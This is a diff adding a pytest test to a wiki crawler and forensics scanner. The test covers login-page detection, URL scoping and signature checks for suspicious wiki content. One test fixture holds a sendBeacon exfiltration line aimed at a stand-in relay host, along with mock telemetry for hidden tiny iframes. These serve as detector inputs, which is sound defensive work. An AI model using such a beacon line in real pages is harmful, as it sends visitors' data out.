@@ -4263,6 +4263,343 @@ def test_pass11_forensic_spec_parity_audit_fixes(tmp_path: Path) -> None:
     assert _is_prowiki_surface("https://www.dorfwiki.org/wiki.cgi?WillkommenImWiki", "<html><body>Minimal</body></html>") is True
 
 
+def test_pass12_live_db_parity_apihelp_encoded_login_carriers_subpath_and_fixedpoint(tmp_path: Path) -> None:
+    """Pass 12 live-DB replay & spec-parity fixes:
+    1. Percent-encoded MediaWiki login URLs (Spezial%3AAnmelden / Special%3AUserLogin), German login bodies/titles
+       (malang.czis.de), and MediaWiki Special:ApiHelp / Spezial:API-Hilfe / api.php?action=help exclusion
+       (b3313official.miraheze.org).
+    2. _synthesize_runtime_and_script_candidates checks decoded carrier layers (update_detection.md §6.1/§6.2).
+    3. Sub-path MediaWiki prefix scoping (/<subwiki>/w/index.php & /<subwiki>/w/api.php) in frontier & MediaWikiAdapter.
+    4. Cross-subwiki cgi_base discovery guard in UseModProWikiAdapter & OddmuseAdapter.
+    5. Fixed-point Pass A2 re-verification eliminates transitive corroboration chains (signatures, pass2, vault).
+    6. Benign chat-platform bots & generic software compounds (TelegramPIMBot, SwarmPlayer on fabien.benetou.fr).
+    """
+    import asyncio
+
+    import httpx
+
+    from sentinal_wiki_spider.crawler.adapters.oddmuse import OddmuseAdapter
+    from sentinal_wiki_spider.crawler.frontier import _extract_subwiki_path_prefix
+    from sentinal_wiki_spider.crawler.pass2_orchestrator import (
+        Pass2JobConfig,
+        _crawl_single_wiki_async,
+        _Pass2JobControl,
+        _synthesize_runtime_and_script_candidates,
+    )
+    from sentinal_wiki_spider.forensics.vault_compiler import validate_records_async
+
+    # 1a. Percent-encoded MediaWiki login URLs & German login page title/body (malang.czis.de [2213])
+    assert (
+        classify_access_restriction(
+            200,
+            "<html><head><title>Anmelden – Malang Wiki</title></head><body>Benutzername Passwort</body></html>",
+            title="Anmelden – Malang Wiki",
+            final_url="https://malang.czis.de/index.php?returnto=Spezial%3ARecentChanges&title=Spezial%3AAnmelden",
+        )
+        == "requires_login"
+    )
+    assert (
+        classify_access_restriction(
+            200,
+            "<html><head><title>Malang Wiki</title></head><body><p>Du musst dich anmelden, um Seiten lesen zu können.</p></body></html>",
+        )
+        == "requires_login"
+    )
+    fq_malang = PriorityFrontierQueue(seed_urls=["https://malang.czis.de/"])
+    assert (
+        fq_malang.is_in_scope(
+            "https://malang.czis.de/index.php?returnto=Spezial%3ARecentChanges&title=Spezial%3AAnmelden"
+        )
+        is False
+    )
+    assert fq_malang.is_in_scope("https://malang.czis.de/index.php?title=Spezial%3AAPI-Hilfe") is False
+
+    # 1b. Special:ApiHelp / api.php?action=help blocked in frontier & MediaWikiAdapter (b3313official [4802])
+    fq_b3313 = PriorityFrontierQueue(seed_urls=["https://b3313official.miraheze.org/wiki/Main_Page"])
+    assert fq_b3313.is_in_scope("https://b3313official.miraheze.org/wiki/Special:ApiHelp") is False
+    assert fq_b3313.is_in_scope("https://b3313official.miraheze.org/wiki/Special:ApiHelp/edit") is False
+    assert fq_b3313.is_in_scope("https://b3313official.miraheze.org/w/api.php?action=help&modules=edit") is False
+    assert fq_b3313.is_in_scope("https://b3313official.miraheze.org/w/api.php?action=query&list=recentchanges&format=json") is True
+
+    mw_apihelp_snap = build_snapshot_from_response(
+        url="https://b3313official.miraheze.org/wiki/Main_Page",
+        final_url="https://b3313official.miraheze.org/wiki/Main_Page",
+        http_status=200,
+        headers={"content-type": "text/html"},
+        raw_text=(
+            "<html><head><title>The Official B3313 Wiki</title><meta name='generator' content='MediaWiki 1.42'></head>"
+            "<body><div id='mw-content-text'>"
+            "<a href='/wiki/Special:ApiHelp'>API help</a>"
+            "<a href='/w/api.php?action=help&modules=edit'>Edit API help</a>"
+            "<a href='/index.php?title=Spezial%3AAnmelden'>Anmelden</a>"
+            "<a href='/wiki/List_of_Areas'>List of Areas</a>"
+            "</div></body></html>"
+        ),
+        wiki_engine="mediawiki",
+    )
+    mw_ext = MediaWikiAdapter().extract(mw_apihelp_snap)
+    mw_all_urls = mw_ext.priority_followup_urls + mw_ext.followup_urls
+    assert not any("apihelp" in u.lower() or "action=help" in u.lower() or "anmelden" in u.lower() for u in mw_all_urls)
+    assert any("List_of_Areas" in u for u in mw_all_urls)
+
+    # 1c. End-to-end Pass 2 crawl of private MediaWiki with public Main_Page + ApiHelp links -> requires_login
+    def _private_mw_apihelp_handler(request: httpx.Request) -> httpx.Response:
+        u = str(request.url)
+        ul = u.lower()
+        if "api.php" in ul and "action=query" in ul:
+            return httpx.Response(
+                200,
+                text='{"error":{"code":"readapidenied","info":"You need read permission to use this module."}}',
+                headers={"content-type": "application/json"},
+                request=request,
+            )
+        if "main_page" in ul and "action=" not in ul:
+            help_links = "".join(
+                f"<a href='/w/api.php?action=help&modules=m{i}'>Help {i}</a>"
+                f"<a href='/wiki/Special:ApiHelp/m{i}'>ApiHelp {i}</a>"
+                for i in range(15)
+            )
+            return httpx.Response(
+                200,
+                text=(
+                    "<html><head><title>The Official B3313 Wiki</title>"
+                    "<meta name='generator' content='MediaWiki 1.42'></head>"
+                    f"<body><div id='mw-content-text'><p>Welcome!</p>{help_links}"
+                    "<a href='/wiki/B3313'>B3313</a><a href='/wiki/List_of_Areas'>Areas</a>"
+                    "</div></body></html>"
+                ),
+                headers={"content-type": "text/html"},
+                request=request,
+            )
+        return httpx.Response(
+            200,
+            text=(
+                "<html><head><title>Permission error - The Official B3313 Wiki</title>"
+                "<meta name='generator' content='MediaWiki 1.42'></head>"
+                "<body><h1>Permission error</h1><p>You do not have permission to read this page.</p></body></html>"
+            ),
+            headers={"content-type": "text/html"},
+            request=request,
+        )
+
+    eng = create_db_engine(f"sqlite:///{tmp_path / 'pass12_b3313.db'}")
+    init_db(eng)
+    try:
+        with get_session(engine=eng) as session:
+            repo = WikiSpiderRepository(session)
+            w_priv = repo.upsert_wiki_target(
+                pass1_job_id=None,
+                ip_address="198.51.100.88",
+                port=443,
+                scheme="https",
+                hostname="b3313priv.example",
+                candidate_url="https://b3313priv.example/wiki/Main_Page",
+                api_endpoint_url="https://b3313priv.example/w/api.php",
+                is_alive=True,
+                is_wiki=True,
+                wiki_engine="mediawiki",
+                wiki_confidence_score=0.95,
+            )
+            j_priv = repo.create_pass2_job(
+                name="Private MW ApiHelp Guard",
+                wiki_target_ids=[w_priv.id],
+                seed_urls=[w_priv.candidate_url or ""],
+            )
+            session.commit()
+
+            async def _run_priv() -> None:
+                async with httpx.AsyncClient(
+                    transport=httpx.MockTransport(_private_mw_apihelp_handler),
+                    follow_redirects=True,
+                ) as client:
+                    await _crawl_single_wiki_async(
+                        wiki=w_priv,
+                        job=j_priv,
+                        client=client,
+                        browser_pool=None,
+                        config=Pass2JobConfig(max_pages_per_wiki=20, max_depth=1, request_timeout_sec=3.0),
+                        session=session,
+                        repo=repo,
+                        ctrl=_Pass2JobControl(),
+                        emit=lambda _ev, _pl: None,
+                    )
+
+            asyncio.run(_run_priv())
+            w_priv_after = repo.get_wiki_target(w_priv.id)
+            assert w_priv_after is not None
+            assert w_priv_after.ai_verdict == "requires_login"
+            assert w_priv_after.pass2_status == "requires_login"
+    finally:
+        eng.dispose()
+
+    # 2. _synthesize_runtime_and_script_candidates corroborates live-page beacons/iframes against decoded carriers
+    carrier_snap = build_snapshot_from_response(
+        url="https://wiki.example/wiki.cgi?id=CarrierPage",
+        final_url="https://wiki.example/wiki.cgi?id=CarrierPage",
+        http_status=200,
+        headers={"content-type": "text/html"},
+        raw_text="<html><body><p>Base64 payload stored in carrier only.</p></body></html>",
+        wiki_engine="usemod_prowiki",
+    )
+    carrier_snap.isolated_wiki_prose = "Base64 payload stored in carrier only."
+    carrier_snap.browser_verification = BrowserVerificationResult(
+        page_url=carrier_snap.final_url,
+        final_url=carrier_snap.final_url,
+        verdict=BrowserDOMVerdict.DOM_PROSE_CONFIRMED,
+        browser_score=0.96,
+        carrier_sandbox_executed=False,
+        runtime_telemetry=RuntimeTelemetry(
+            cross_origin_exfil_beacons=[
+                {"kind": "sendBeacon", "url": "https://custom-drop-relay.example/collect", "exfil_host": False}
+            ],
+            hidden_iframes=[
+                {"src": "https://custom-drop-relay.example/frame.html", "is_tiny_2x2": True}
+            ],
+        ),
+    )
+    synth_hits = _synthesize_runtime_and_script_candidates(
+        carrier_snap,
+        is_authentic_wiki=True,
+        is_non_wiki_app=False,
+        existing_rule_ids=set(),
+        decoded_carrier_texts=["navigator.sendBeacon('https://custom-drop-relay.example/collect', data)"],
+    )
+    synth_rids = {m.rule_id for m in synth_hits}
+    assert "SIG_SEND_BEACON_NO_CORS_LEAK" in synth_rids
+    assert "SIG_DOM_MUTATION_SCRIPT_INJECTION" in synth_rids
+
+    # 3. Sub-path MediaWiki prefix scoping (/<subwiki>/w/index.php & /<subwiki>/w/api.php)
+    assert _extract_subwiki_path_prefix("/teamwiki/w/index.php") == "/teamwiki/"
+    assert _extract_subwiki_path_prefix("/teamwiki/w/api.php") == "/teamwiki/"
+    fq_mw_sub = PriorityFrontierQueue(seed_urls=["https://farm.example/teamwiki/w/index.php"])
+    assert fq_mw_sub.is_in_scope("https://farm.example/teamwiki/wiki/Main_Page") is True
+    assert fq_mw_sub.is_in_scope("https://farm.example/teamwiki/w/api.php?action=query&list=recentchanges") is True
+    assert fq_mw_sub.is_in_scope("https://farm.example/otherwiki/wiki/Main_Page") is False
+
+    mw_sub_snap = build_snapshot_from_response(
+        url="https://farm.example/teamwiki/w/index.php?title=Main_Page",
+        final_url="https://farm.example/teamwiki/w/index.php?title=Main_Page",
+        http_status=200,
+        headers={"content-type": "text/html"},
+        raw_text="<html><head><meta name='generator' content='MediaWiki 1.42'></head><body><div id='mw-content-text'>Hello</div></body></html>",
+        wiki_engine="mediawiki",
+    )
+    mw_sub_ext = MediaWikiAdapter().extract(mw_sub_snap)
+    assert any(u.startswith("https://farm.example/teamwiki/w/api.php?") for u in mw_sub_ext.priority_followup_urls)
+    assert not any(u.startswith("https://farm.example/w/api.php") for u in mw_sub_ext.priority_followup_urls)
+    assert not any(u.startswith("https://farm.example/wiki/") for u in mw_sub_ext.priority_followup_urls)
+
+    # 4. Cross-subwiki cgi_base discovery guard in UseModProWikiAdapter & OddmuseAdapter
+    pro_dir_snap = build_snapshot_from_response(
+        url="https://www.wikiservice.at/support/",
+        final_url="https://www.wikiservice.at/support/",
+        http_status=200,
+        headers={"content-type": "text/html"},
+        raw_text=(
+            "<html><body>"
+            "<a href='https://www.wikiservice.at/gruender/wiki.cgi?HomePage'>Gruender</a>"
+            "<a href='https://www.wikiservice.at/support/wiki.cgi?HomePage'>Support</a>"
+            "</body></html>"
+        ),
+        wiki_engine="usemod_prowiki",
+    )
+    pro_dir_ext = UseModProWikiAdapter().extract(pro_dir_snap)
+    assert any("/support/wiki.cgi?action=rc" in u for u in pro_dir_ext.priority_followup_urls)
+    assert not any("/gruender/wiki.cgi" in u for u in pro_dir_ext.priority_followup_urls)
+
+    odd_dir_snap = build_snapshot_from_response(
+        url="https://farm.example/subodd/",
+        final_url="https://farm.example/subodd/",
+        http_status=200,
+        headers={"content-type": "text/html"},
+        raw_text=(
+            "<html><body>"
+            "<a href='https://farm.example/other/wiki.pl?HomePage'>Other</a>"
+            "<a href='https://farm.example/subodd/wiki.pl?HomePage'>SubOdd</a>"
+            "</body></html>"
+        ),
+        wiki_engine="oddmuse",
+    )
+    odd_dir_ext = OddmuseAdapter().extract(odd_dir_snap)
+    assert any("/subodd/wiki.pl?action=rc" in u for u in odd_dir_ext.priority_followup_urls)
+    assert not any("/other/wiki.pl" in u for u in odd_dir_ext.priority_followup_urls)
+
+    # 5. Transitive Pass A2 fixed-point re-verification:
+    # `=== BEGIN ===` (fails A1) -> `zenodo.org` (passes A1 via bogus delim, fails A2 iter 1)
+    # -> `WillkommenImWiki` (passes A1 & A2 iter 1 via zenodo, MUST fail A2 iter 2!)
+    transitive_text = (
+        "WillkommenImWiki\n"
+        "=== BEGIN ===\n"
+        "Reference archive published at https://zenodo.org/record/7654321 for a community seminar.\n"
+    )
+    trans_hits = evaluate_signatures(
+        transitive_text,
+        url="https://wiki.example/sub/wiki.cgi?id=WillkommenImWiki",
+        context={
+            "author": "HumanEditor",
+            "page_slug": "WillkommenImWiki",
+            "revision_timestamp": "2026-06-18T10:00:00Z",
+            "has_authoritative_timestamp": True,
+        },
+        verify_semantics=True,
+        isolated_prose=transitive_text,
+        is_authentic_wiki=True,
+    )
+    assert trans_hits == []
+
+    # Same transitive chain in vault_compiler.validate_records_async
+    trans_html = f"<html><head><title>WillkommenImWiki</title></head><body><div id='content'><p>{transitive_text}</p></div></body></html>"
+    vault_res = asyncio.run(
+        validate_records_async(
+            [
+                ExportedFindingRecord(
+                    rule_id=rid,
+                    wiki_url="https://wiki.example/sub/wiki.cgi",
+                    wiki_engine="usemod_prowiki",
+                    page_url="https://wiki.example/sub/wiki.cgi?id=WillkommenImWiki",
+                    page_slug="WillkommenImWiki",
+                    page_http_status=200,
+                    matched_snippet=snip,
+                    cleaned_text=transitive_text,
+                    extracted_post_text=transitive_text,
+                    raw_html=trans_html,
+                )
+                for rid, snip in (
+                    ("SIG_DELIMITER_ENVELOPE", "=== BEGIN ==="),
+                    ("SIG_CACHED_BENCHMARK_DATASET", "https://zenodo.org/record/7654321"),
+                    ("SIG_LAUNCHPAD_HUB_ROUTING", "WillkommenImWiki"),
+                )
+            ],
+            mode="offline",
+        )
+    )
+    assert all(f.verdict == ValidationVerdict.REJECTED_FALSE_POSITIVE for t in vault_res.targets for f in t.all_findings)
+
+    # 6. Benign chat-platform bots & generic software compounds (fabien.benetou.fr [4629])
+    for benign_tok in ("TelegramPIMBot", "DiscordModBot", "SwarmPlayer", "SequenceDiagram"):
+        b_hits = evaluate_signatures(
+            f"Notes about {benign_tok} configuration.",
+            url="https://fabien.benetou.fr/pmwiki.php?n=Tools.Notes",
+            context={"page_slug": "Tools.Notes", "author": "Fabien"},
+            verify_semantics=True,
+            isolated_prose=f"Notes about {benign_tok} configuration.",
+            is_authentic_wiki=True,
+        )
+        assert not any(h.rule_id == "SIG_CAMELCASE_SWARM_HANDLE_OR_PAGE" for h in b_hits), f"FP on {benign_tok}"
+    # Genuine swarm bots/agents still match
+    for real_tok in ("ResearchScoutBot2", "AgentCoordBot", "SwarmCoord13"):
+        r_hits = evaluate_signatures(
+            f"Edit by {real_tok}.",
+            url="https://wiki.example/wiki.cgi?id=Board",
+            context={"page_slug": "Board", "author": real_tok},
+            verify_semantics=True,
+            isolated_prose=f"Edit by {real_tok}.",
+            is_authentic_wiki=True,
+        )
+        assert any(h.rule_id == "SIG_CAMELCASE_SWARM_HANDLE_OR_PAGE" for h in r_hits), f"Missed {real_tok}"
+
+
+
 
 
 
